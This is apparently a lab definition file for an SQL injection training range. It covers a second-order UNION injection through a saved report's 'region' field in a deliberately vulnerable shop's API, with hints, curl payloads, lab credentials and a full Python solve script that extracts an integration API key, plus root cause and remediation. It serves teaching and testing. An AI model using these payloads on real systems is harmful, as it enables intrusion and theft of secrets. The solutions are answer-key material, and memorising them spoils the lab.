@@ -1,0 +1,298 @@
+# REST-INS-02 — Saved reports in the analyst API
+# Lab data for SQLi Range. The academy and the shop load the catalogue from these files; validators,
+# exploits and the vulnerable/secure implementations stay in services/nexamart.
+# Text fields may contain authored HTML. Placeholders filled per instance: {collab}, {marker},
+# {threshold}, {cap}. The solution script is labs/REST-INS-02/solve.py, shown as the walkthrough's last step.
+id: REST-INS-02
+order: 54
+title: Saved reports in the analyst API
+category: rest-api
+technique: second
+techniques:
+- second
+- union
+api: rest
+difficulty: Insane
+engine: mysql
+optional: false
+cwe:
+- CWE-89
+summary: A role-only feature found in the back office, a definition stored safely, and a report that trusts it.
+scenario: 'Analysts save regional sales reports and run them from scripts. The API for it is not in the public OpenAPI document:
+  it is described on the back office''s Reports page, which only analysts and administrators see. You have an analyst''s
+  account.'
+objective: Read the production API key of the <b>Helpdesk Sync</b> integration (it starts with <code>hdsync_prod_</code>).
+  Where it is stored is part of the lab.
+application:
+  feature: api.reports.saved_run
+  feature_name: Analyst saved reports (finding them is part of the lab)
+  route: 'The NexaMart mobile API (/api) and the back office: which endpoints take part is part of the lab'
+  parameter: region of a saved report, stored by POST /api/v2/reports/saved and used by GET /api/v2/reports/saved/{id}/run
+  query_context: String literal in WHERE t.region = '…' over a derived table; 3 columns shown; errors are a generic 500
+  verbose_errors: false
+  entry_point: /api/
+completion:
+  validator: kb_key_disclosed
+  condition: A response of this lab instance contained the Helpdesk Sync production API key, which you did not send.
+  evidence: The query layer records what each injected statement returned; a result or an error message holding this instance's
+    random Helpdesk Sync key completes the lab.
+prerequisites:
+- curl, or Burp Suite with the traffic of the tab the Launch button opened, and Python 3 for the script.
+- UNI-01, SEC-01 and REST-03 help.
+learning_objectives:
+- Find an API that only a role's pages describe.
+- Chain a stored definition with the job that runs it (second order).
+- 'Complete a UNION extraction through the stored value: column count, catalogue, data.'
+accounts:
+- username: riley.chen
+  password: Insights!24
+  role: Analyst (your account)
+  you: true
+hints:
+- Sign in with the analyst account and look around the back office it opens.
+- The report definition is stored as JSON and looks harmless. When does the region reach SQL?
+- 'Save a region with a quote and run the report: 500. Then count columns with <code>UNION SELECT</code>.'
+- <code>information_schema.tables</code>, then <code>CONCAT()</code> to fit several columns into the label.
+solution:
+  walkthrough:
+  - text: 'Launch the lab and copy the shop tab''s <code>nexamart_session</code> cookie. Every request below sends it: without
+      it the shop answers from the live store, not your lab.'
+    code: |-
+      SHOP=http://127.0.0.1:8380
+      C='nexamart_session=<your cookie value>'
+  - text: 'Step 1 (shop page, discovery). Sign in as <code>riley.chen</code> / <code>Insights!24</code>: the back office
+      opens on Reports. Its last card documents the saved-reports API and its three routes. Copy the analyst''s API key
+      from <code>/account</code>.'
+    code: K='nxk_2_<from the account page>'
+  - text: 'Step 2 (API). Save a report for Texas and run it: revenue and orders by category.'
+    code: |-
+      save() { curl -s -b "$C" -H "Authorization: Bearer $K" -H 'Content-Type: application/json' "$SHOP/api/v2/reports/saved" -d "$(python3 -c 'import json,sys; print(json.dumps({"name": "r", "metric": "revenue", "region": sys.argv[1]}))' "$1")" | python3 -c 'import json,sys; print(json.load(sys.stdin)["run"])'; }
+      run() { curl -s -b "$C" -H "Authorization: Bearer $K" "$SHOP$(save "$1")"; echo; }
+      run TX
+  - text: 'Step 3 (API, second order). Saving <code>TX''</code> works; running it answers 500. Count the columns: three.'
+    code: |-
+      run "TX'"
+      run "x' UNION SELECT 'a',1,1-- -"
+  - text: Step 4 (API, UNION). List the tables, then read the integrations.
+    code: |-
+      run "x' UNION SELECT table_name,1,1 FROM information_schema.tables WHERE table_schema=DATABASE()-- -"
+      run "x' UNION SELECT CONCAT(provider,':',environment,':',api_key),1,1 FROM kb_integrations-- -"
+      # "label": "Helpdesk Sync:production:hdsync_prod_…"   Solved.
+  - text: The complete solution script (<code>labs/REST-INS-02/solve.py</code>, standard library only). It repeats every
+      step above against the launched lab and prints what it recovered.
+    code: |
+      #!/usr/bin/env python3
+      """REST-INS-02: Saved reports in the analyst API. Complete solution script.
+
+      Reads the Helpdesk Sync production API key through the analysts' saved reports: the back office's Reports page
+      documents the API (analysts only), a report's region is stored safely, and running the report concatenates it,
+      so a UNION reads any table.
+
+      Usage: python3 solve.py --shop http://127.0.0.1:8380 --cookie '<nexamart_session of the launched tab>'
+
+      Standard library only, no internet needed; runs in under a minute.
+      """
+      import argparse
+      import http.cookies
+      import json
+      import re
+      import sys
+      import time
+      import urllib.error
+      import urllib.parse
+      import urllib.request
+
+      LEARNER = ("casey.morgan", "NexaShop!24")
+      NEW_PASSWORD = "Takeover-Pass-2024!"
+      TOKEN_ALPHABET = "0123456789abcdefghijklmnopqrstuvwxyz"  # reset tokens: 20 lowercase letters and digits
+
+
+      class Failed(Exception):
+          """A step did not answer as the vulnerable build does (for example on the patched build)."""
+
+
+      class _NoRedirect(urllib.request.HTTPRedirectHandler):
+          def redirect_request(self, *args, **kwargs):
+              return None
+
+
+      class Shop:
+          """A small HTTP client for the shop: keeps its cookies and does not follow redirects."""
+
+          def __init__(self, base: str, cookie: str):
+              self.base = base.rstrip("/")
+              self.cookies = {"nexamart_session": cookie}
+              self.opener = urllib.request.build_opener(_NoRedirect)
+
+          def request(self, method, path, body=None, headers=None):
+              headers = dict(headers or {})
+              headers["Cookie"] = "; ".join(f"{k}={v}" for k, v in self.cookies.items())
+              if isinstance(body, str):
+                  body = body.encode("utf-8")
+              req = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+              try:
+                  with self.opener.open(req, timeout=60) as r:
+                      status, hdrs, data = r.status, r.headers, r.read()
+              except urllib.error.HTTPError as e:
+                  status, hdrs, data = e.code, e.headers, e.read()
+              for raw in hdrs.get_all("Set-Cookie") or []:
+                  jar = http.cookies.SimpleCookie()
+                  jar.load(raw)
+                  self.cookies.update({name: morsel.value for name, morsel in jar.items()})
+              return status, {k.lower(): v for k, v in hdrs.items()}, data.decode("utf-8", "replace")
+
+
+      def call(shop, method, path, key=None, body=None, headers=None):
+          """One API request; JSON bodies are encoded here. Returns (status, headers, parsed JSON or None, text)."""
+          headers = dict(headers or {})
+          if key:
+              headers["Authorization"] = f"Bearer {key}"
+          if body is not None and not isinstance(body, (str, bytes)):
+              body = json.dumps(body)
+              headers.setdefault("Content-Type", "application/json")
+          status, hdrs, text = shop.request(method, path, body, headers)
+          try:
+              data = json.loads(text)
+          except ValueError:
+              data = None
+          return status, hdrs, data, text
+
+
+      def post_form(shop, path, fields, page=None):
+          status, _, html = shop.request("GET", page or path)
+          m = re.search(r'name="csrf_token" value="([^"]+)"', html)
+          if not m:
+              raise Failed(f"no form on {page or path} (HTTP {status})")
+          body = urllib.parse.urlencode(dict(fields, csrf_token=m.group(1)))
+          return shop.request("POST", path, body, {"Content-Type": "application/x-www-form-urlencoded"})
+
+
+      def sign_in(shop, username, password):
+          status, headers, _ = post_form(shop, "/account/login", {"username": username, "password": password})
+          if status != 302:
+              raise Failed(f"could not sign in as {username}")
+          return headers.get("location", "")
+
+
+      def api_key(shop):
+          """The signed-in account's API key, from the account page."""
+          _, _, html = shop.request("GET", "/account")
+          m = re.search(r'value="(nxk_[0-9]+_[0-9a-f]{24})"', html)
+          if not m:
+              raise Failed("no API key on the account page")
+          return m.group(1)
+
+
+      def bisect(oracle, alphabet=TOKEN_ALPHABET, length=20):
+          """Read a secret one character at a time; oracle(position, code) answers: is that character's code > code?"""
+          out = ""
+          for pos in range(1, length + 1):
+              lo, hi = 0, len(alphabet) - 1
+              while lo < hi:
+                  mid = (lo + hi) // 2
+                  if oracle(pos, ord(alphabet[mid])):
+                      lo = mid + 1
+                  else:
+                      hi = mid
+              out += alphabet[lo]
+              print(f"  {pos:2d}/{length} {out}", file=sys.stderr)
+          return out
+
+
+      def take_over(shop, token):
+          """Use the reset token, choose a new password and sign in as administrator."""
+          page = f"/account/reset-password?token={token}"
+          if 'name="confirm"' not in shop.request("GET", page)[2]:
+              raise Failed(f"the reset page rejected the token {token!r}")
+          status, _, _ = post_form(shop, "/account/reset-password",
+                                   {"token": token, "password": NEW_PASSWORD, "confirm": NEW_PASSWORD}, page=page)
+          if status != 302:
+              raise Failed("the new password was not accepted")
+          if "/admin" not in sign_in(shop, "administrator", NEW_PASSWORD):
+              raise Failed("signed in, but not to the back office")
+
+
+      def main(solve):
+          parser = argparse.ArgumentParser(description=__doc__.splitlines()[0])
+          parser.add_argument("--shop", default="http://127.0.0.1:8380", help="the shop's URL (default: %(default)s)")
+          parser.add_argument("--cookie", required=True, help="the nexamart_session cookie of the tab the lab opened")
+          parser.add_argument("--collab", default="", help="your collaborator domain, from the lab page (out-of-band labs)")
+          args = parser.parse_args()
+          started = time.monotonic()
+          try:
+              result = solve(Shop(args.shop, args.cookie), args)
+          except Failed as exc:
+              sys.exit(f"Failed: {exc}")
+          print(f"Done in {time.monotonic() - started:.0f} s: {result}")
+
+
+      ANALYST = ("riley.chen", "Insights!24")
+
+
+      def solve(shop, args):
+          # 1. Page: the analyst's back office documents the saved-reports API.
+          sign_in(shop, *ANALYST)
+          if "/api/v2/reports/saved" not in shop.request("GET", "/admin/reports")[2]:
+              raise Failed("the Reports page does not describe the saved-reports API")
+          key = api_key(shop)
+
+          # 2. API: save a report, then run it.
+          def run(region):
+              status, _, saved, _ = call(shop, "POST", "/api/v2/reports/saved", key,
+                                         {"name": "Regional check", "metric": "revenue", "region": region})
+              if status != 201:
+                  raise Failed(f"the report was not saved ({status})")
+              status, _, data, _ = call(shop, "GET", saved["run"], key)
+              return status, (data or {}).get("rows") or []
+
+          print("TX:", run("TX")[1][:2], file=sys.stderr)
+          # 3. The stored region is concatenated when the report runs (second order).
+          if run("TX'")[0] != 500:
+              raise Failed("the stored region is not concatenated")
+          for n in (1, 2, 3, 4):
+              status, rows = run("x' UNION SELECT " + ",".join(["'a'"] + ["1"] * (n - 1)) + "-- -")
+              if status == 200 and rows:
+                  break
+          else:
+              raise Failed("no UNION result")
+          print("columns:", n, file=sys.stderr)
+          # 4. UNION: the tables, then the integration keys.
+          _, rows = run("x' UNION SELECT table_name,1,1 FROM information_schema.tables WHERE table_schema=DATABASE()-- -")
+          if "kb_integrations" not in {r["label"] for r in rows}:
+              raise Failed("kb_integrations not found")
+          _, rows = run("x' UNION SELECT CONCAT(provider,':',environment,':',api_key),1,1 FROM kb_integrations-- -")
+          found = [r["label"].rsplit(":", 1)[1] for r in rows if ":hdsync_prod_" in str(r["label"])]
+          if not found:
+              raise Failed("no production key")
+          return f"Helpdesk Sync production key {found[0]}"
+
+
+      if __name__ == "__main__":
+          main(solve)
+source_to_sink:
+- 'Source: the region of a saved report (stored by POST /api/v2/reports/saved) — sent to GET /api/v2/reports/saved/{id}/run.'
+- 'Feature: Analyst saved reports.'
+- 'The write is safe: the definition is stored as JSON with a bound insert. Only analysts and administrators may save or
+  run reports.'
+- While this lab runs in vulnerable mode the handler dispatches to region_report() in vulnerable/api_rest_hard.py; otherwise
+  the parameterised region_report() in repositories/api_hard.py runs.
+- 'Sink: the value is concatenated into the SQL text (WHERE t.region = ''…'') and executed by Database.raw() on MySQL 8,
+  as this lab''s own least-privilege account.'
+- 'Observed: the rows (label, orders, revenue); errors are a generic 500 with a reference.'
+root_cause: The report runner trusts the stored definition and concatenates its region into SQL. Restricting the feature
+  to analysts limits who can reach it, not what they can make the query do.
+remediation: The secure build binds the region as a parameter. Validate stored definitions against their schema (a region
+  is a two-letter code) when saving and again when running.
+reset:
+  procedure: drops this lab's database and its database account, clones a fresh copy from the MySQL 8 template, creates
+    a new least-privilege account and writes newly randomised secrets (the reset token, the staff coupon, the integration
+    keys and Dana Whitfield's contact details). The instance's generation number goes up, so any shop session still bound
+    to the old instance is signed out, and everything the chain stored (addresses, saved reports, webhooks, returns, alerts)
+    is gone. Your progress record (solved before, hints, solution viewed) is kept.
+code:
+  vulnerability: NXV-REST-INS-02
+  vulnerable: nexamart.storefront.vulnerable.api_rest_hard.region_report
+  secure: nexamart.storefront.repositories.api_hard.region_report
+  solution_script: labs/REST-INS-02/solve.py
+regression_test: tests/test_labs.py::test_lab_is_exploitable_and_validated and ::test_secure_version_blocks_the_exploit
+  (solve.py in process), tests/test_hard_gateway.py (solve.py through the gateway)
